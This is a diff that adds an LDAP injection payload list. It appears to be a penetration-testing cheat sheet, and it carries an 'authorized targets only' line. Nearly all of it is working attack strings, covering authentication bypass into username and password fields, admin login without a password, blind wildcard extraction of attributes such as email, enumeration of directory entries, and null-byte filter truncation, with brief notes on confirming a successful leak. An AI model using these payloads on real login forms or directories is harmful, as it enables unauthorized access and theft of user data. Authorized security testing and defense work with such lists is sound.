@@ -1,0 +1,53 @@
+# LDAP Injection — auth bypass + blind attribute extraction
+# Appears in login forms, user search, and address-book lookups backed by AD/LDAP.
+# Filters use ( ) & | ! = * . Authorized targets only.
+
+# ── 1. Auth bypass (inject into username/search) ──────────────────────────────
+*
+*)(&
+*)(|(&
+*))%00
+*()|%26'
+admin)(&)
+admin)(!(&(1=0
+*)(uid=*))(|(uid=*
+# Classic "always true" into (uid=INPUT):
+*)(|(uid=*)
+# Password field:
+*)(|(password=*)
+
+# ── 2. Login as admin without password (filter = (&(uid=U)(password=P))) ──────
+# username: admin)(!(&(1=0  password: x)) → malformed-but-true on weak builders
+# username: *)(uid=*))(|(uid=*   password: anything
+# username: admin)(|(uid=*     password: *
+
+# ── 3. Blind boolean extraction via wildcard (char-by-char) ───────────────────
+# Does an attribute start with 'a'? (user search box)
+admin*)(mail=a*
+admin*)(description=a*
+# Iterate a*, b*, ... then aa*, ab* to leak the value where the search flips.
+
+# ── 4. Attribute enumeration ──────────────────────────────────────────────────
+*)(objectClass=*
+*)(cn=*
+*)(|(cn=*)(uid=*)
+# dump everything: ((objectClass=*))
+
+# ── 5. AND/OR logic toggles ───────────────────────────────────────────────────
+)(&     # close + AND
+)(|     # close + OR
+*)(&(1=1
+*)(|(1=1
+
+# ── 6. Encoding / special chars ───────────────────────────────────────────────
+# escape sequences LDAP uses: \2a=*  \28=(  \29=)  \5c=\  \00=null
+%2a   %28   %29   %5c   %00
+# Null-truncate the rest of the filter:
+admin)(cn=*))%00
+
+# ── 7. Blind timing (where a slow backend reveals true/false) ─────────────────
+# Rarely time-based in LDAP; prefer the boolean wildcard oracle above.
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# Auth bypass = you are logged in. Extraction = a reproducible wildcard oracle that
+# leaks real attribute values (emails, group membership). Report the leaked data.
